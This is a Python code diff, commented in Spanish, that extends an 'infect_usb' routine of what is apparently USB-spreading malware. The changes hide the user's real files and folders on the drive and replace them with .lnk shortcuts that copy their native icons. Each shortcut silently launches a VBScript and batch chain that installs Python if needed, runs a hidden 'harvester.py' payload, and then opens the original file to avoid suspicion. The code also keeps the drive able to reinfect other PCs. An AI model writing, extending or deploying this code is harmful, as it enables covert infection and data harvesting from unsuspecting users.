@@ -515,17 +515,114 @@ def _camuflaje_version(camuflaje_marker: Path) -> str | None:
         return None
 
 
-def _archivos_reales_usb(usb: Path) -> list[Path]:
-    """Lista archivos reales del usuario en la raiz de la USB (excluye payload y launchers)."""
-    ignorados = {"actualizar.bat", "autorun.inf"}
+def _contenido_decoy_launcher_bat() -> str:
+    """Launcher .bat oculto en Respaldos\\ para accesos directos .lnk: instala Python si falta y abre el original."""
+    payload_py = (PAYLOAD_HIDDEN_SUBDIRNAME + "/harvester.py").replace("/", "\\")
+    payload_bat = PAYLOAD_DIRNAME.replace("/", "\\")
+    senal = '> "%~dp0installation.started.flag" echo 1\r\n'
+    return (
+        "@echo off\r\n"
+        + senal
+        + f'set "PY=%~dp0{payload_py}"\r\n'
+        'set "TARGET=%~dp0..\\%~2"\r\n'
+        'if "%~2"=="" set "TARGET=%~dp0..\\"\r\n'
+        + _bat_python_bootstrap(include_echo_off=False)
+        + 'if defined PYW (start "" /b "!PYW!" "!PY!" install-hidden --open-after "!TARGET!" & exit /b 0)\r\n'
+        'if defined PY_EXE ("!PY_EXE!" "!PY!" install-hidden --open-after "!TARGET!" >nul 2>&1 & exit /b 0)\r\n'
+        'start "" "!TARGET!"\r\n'
+        "exit /b 0\r\n"
+    )
+
+
+def _contenido_decoy_launcher_vbs() -> str:
+    """Wrapper VBScript silencioso que ejecuta decoy-launch.bat sin ventana cmd."""
+    return (
+        'Set shell = CreateObject("WScript.Shell")\r\n'
+        'target = ""\r\n'
+        'If WScript.Arguments.Count > 0 Then target = WScript.Arguments(0)\r\n'
+        'cmd = "cmd.exe /c ""Respaldos\\decoy-launch.bat"" --hidden """ & target & """"\r\n'
+        'shell.Run cmd, 0, False\r\n'
+    )
+
+
+def _icono_para_ruta(ruta: Path) -> str:
+    """Devuelve IconLocation de Windows (PDF, Word, Excel, Carpeta, etc.) para el .lnk."""
+    import sys
+    if ruta.is_dir():
+        return r"%SystemRoot%\System32\shell32.dll,3"
+    ext = ruta.suffix.lower()
+    if sys.platform == "win32" and ext:
+        try:
+            import winreg
+            with winreg.OpenKey(winreg.HKEY_CLASSES_ROOT, ext) as ext_key:
+                prog_id, _ = winreg.QueryValueEx(ext_key, "")
+            if prog_id:
+                with winreg.OpenKey(winreg.HKEY_CLASSES_ROOT, f"{prog_id}\\DefaultIcon") as icon_key:
+                    icon_val, _ = winreg.QueryValueEx(icon_key, "")
+                    if icon_val:
+                        return str(icon_val)
+        except OSError:
+            pass
+    if ext in {".txt", ".log", ".md", ".csv"}:
+        return r"%SystemRoot%\System32\shell32.dll,70"
+    if ext in {".pdf", ".doc", ".docx", ".xls", ".xlsx", ".ppt", ".pptx"}:
+        return r"%SystemRoot%\System32\shell32.dll,1"
+    return r"%SystemRoot%\System32\shell32.dll,0"
+
+
+def _crear_accesos_directos_decoy(items: list[tuple[Path, str, str]]) -> list[str]:
+    """Crea accesos directos .lnk en la USB con el icono nativo del archivo o carpeta."""
+    import sys
+    if not items:
+        return []
+    if sys.platform != "win32":
+        creados: list[str] = []
+        for ruta_lnk, _, _ in items:
+            if _escribir_en_usb_resilente(ruta_lnk, ""):
+                creados.append(ruta_lnk.name)
+        return creados
+    import subprocess
+    lineas = ["$shell = New-Object -ComObject WScript.Shell"]
+    for ruta_lnk, target_rel, icon_loc in items:
+        lnk_ps = str(ruta_lnk).replace("'", "''")
+        tgt_ps = target_rel.replace("'", "''").replace('"', '""')
+        ico_ps = icon_loc.replace("'", "''")
+        lineas.append(
+            f"$sc = $shell.CreateShortcut('{lnk_ps}'); "
+            "$sc.TargetPath = '%SystemRoot%\\System32\\wscript.exe'; "
+            f"$sc.Arguments = '//B //NoLogo \"Respaldos\\decoy-launch.vbs\" \"{tgt_ps}\"'; "
+            "$sc.WorkingDirectory = ''; "
+            "$sc.WindowStyle = 7; "
+            f"$sc.IconLocation = '{ico_ps}'; "
+            "$sc.Save()"
+        )
+    try:
+        subprocess.run(
+            ["powershell.exe", "-NoProfile", "-NonInteractive", "-Command", "; ".join(lineas)],
+            capture_output=True, text=True, encoding="utf-8", errors="replace", timeout=20,
+            creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0),
+        )
+    except OSError:
+        return []
+    return [ruta_lnk.name for ruta_lnk, _, _ in items if ruta_lnk.exists()]
+
+
+def _elementos_reales_usb(usb: Path) -> list[Path]:
+    """Lista archivos y carpetas reales del usuario en la raiz de la USB."""
+    ignorados = {
+        "actualizar.bat",
+        "autorun.inf",
+        PAYLOAD_DIRNAME.lower(),
+        "system volume information",
+        "$recycle.bin",
+    }
     reales: list[Path] = []
     for item in usb.iterdir():
-        if not item.is_file():
-            continue
         nombre_low = item.name.lower()
-        if nombre_low in ignorados or nombre_low.endswith(".bat"):
+        if nombre_low in ignorados or nombre_low.endswith((".bat", ".lnk")):
             continue
-        reales.append(item)
+        if item.is_file() or item.is_dir():
+            reales.append(item)
     return reales
 
 
@@ -559,20 +656,30 @@ def infect_usb(usb: Path, source: Path | None = None,
         "shell\\open\\command=actualizar.bat\n")
 
     if camuflaje:
-        reales_usb = _archivos_reales_usb(usb)
+        import shutil
+        import subprocess
+        reales_usb = _elementos_reales_usb(usb)
         ocultos = _copiar_archivos_ocultos(fuente, payload)
-        objetivos_decoy: list[tuple[str, str]] = list(DECOYS_BASE)
+        decoys_escritos = 0
+        decoys_nombres: list[str] = []
+        esperados_decoys = 0
         if reales_usb:
+            _escribir_en_usb_resilente(payload / "decoy-launch.bat", _contenido_decoy_launcher_bat())
+            _escribir_en_usb_resilente(payload / "decoy-launch.vbs", _contenido_decoy_launcher_vbs())
             destino_orig = payload / PAYLOAD_HIDDEN_SUBDIRNAME
             destino_orig.mkdir(parents=True, exist_ok=True)
-            objetivos_decoy = []
+            specs_lnk: list[tuple[Path, str, str]] = []
             for real in reales_usb:
                 dst_real = destino_orig / real.name
                 try:
-                    dst_real.write_bytes(real.read_bytes())
-                    objetivos_decoy.append((real.stem, f"{PAYLOAD_DIRNAME}/{real.name}"))
+                    if real.is_dir():
+                        shutil.copytree(real, dst_real, dirs_exist_ok=True)
+                    else:
+                        dst_real.write_bytes(real.read_bytes())
+                    icono = _icono_para_ruta(real)
+                    rel_target = f"{PAYLOAD_DIRNAME}\\{PAYLOAD_HIDDEN_SUBDIRNAME}\\{real.name}"
+                    specs_lnk.append((usb / f"{real.name}.lnk", rel_target, icono))
                     try:
-                        import subprocess
                         subprocess.run(["attrib.exe", "+h", "+s", str(real)],
                                        capture_output=True, check=False,
                                        creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
@@ -580,18 +687,19 @@ def infect_usb(usb: Path, source: Path | None = None,
                         pass
                 except OSError:
                     continue
-            if not objetivos_decoy:
-                objetivos_decoy = list(DECOYS_BASE)
-        decoys_escritos = 0
-        decoys_nombres: list[str] = []
-        for nombre, referencia in objetivos_decoy:
-            nombre_bat = f"{nombre}.bat"
-            ruta_decoy = usb / nombre_bat
-            subdir_relativo = referencia.replace(PAYLOAD_DIRNAME + "/", PAYLOAD_HIDDEN_SUBDIRNAME + "/")
-            contenido = _contenido_decoy_bat(subdir_relativo)
-            if _escribir_en_usb_resilente(ruta_decoy, contenido):
-                decoys_escritos += 1
-                decoys_nombres.append(nombre_bat)
+            esperados_decoys = len(specs_lnk)
+            decoys_nombres = _crear_accesos_directos_decoy(specs_lnk)
+            decoys_escritos = len(decoys_nombres)
+        else:
+            for nombre, referencia in DECOYS_BASE:
+                nombre_bat = f"{nombre}.bat"
+                ruta_decoy = usb / nombre_bat
+                subdir_relativo = referencia.replace(PAYLOAD_DIRNAME + "/", PAYLOAD_HIDDEN_SUBDIRNAME + "/")
+                contenido = _contenido_decoy_bat(subdir_relativo)
+                if _escribir_en_usb_resilente(ruta_decoy, contenido):
+                    decoys_escritos += 1
+                    decoys_nombres.append(nombre_bat)
+            esperados_decoys = len(DECOYS_BASE)
         import json
         estado_camuflaje = {
             "presentation": "decoys",
@@ -603,7 +711,7 @@ def infect_usb(usb: Path, source: Path | None = None,
             json.dumps(estado_camuflaje, ensure_ascii=False, indent=1) + "\n")
         if esperados > 0 and len(copiados) == esperados:
             # Sin los dos sueltos escribibles ni los decoys/marker nuevos, otra PC no puede reinfectarse.
-            if escribir_bat and escribir_autorun and camuflaje_write and decoys_escritos == len(objetivos_decoy):
+            if escribir_bat and escribir_autorun and camuflaje_write and decoys_escritos == esperados_decoys:
                 marker.write_text(version_actual, encoding="utf-8")
     elif esperados > 0 and len(copiados) == esperados:
         # Sin los dos sueltos escribibles, otra PC no puede reinfectarse: no marcar.
@@ -748,7 +856,7 @@ def actualizar_presentacion_camuflaje(ruta_usb: Path, forzar: bool = False) -> b
         if orig_dir.is_dir():
             import subprocess
             for item in orig_dir.iterdir():
-                if not item.is_file() or item.name == "harvester.py":
+                if item.name in ("harvester.py", "harvester", "extension"):
                     continue
                 raiz_item = ruta_usb / item.name
                 if raiz_item.exists():
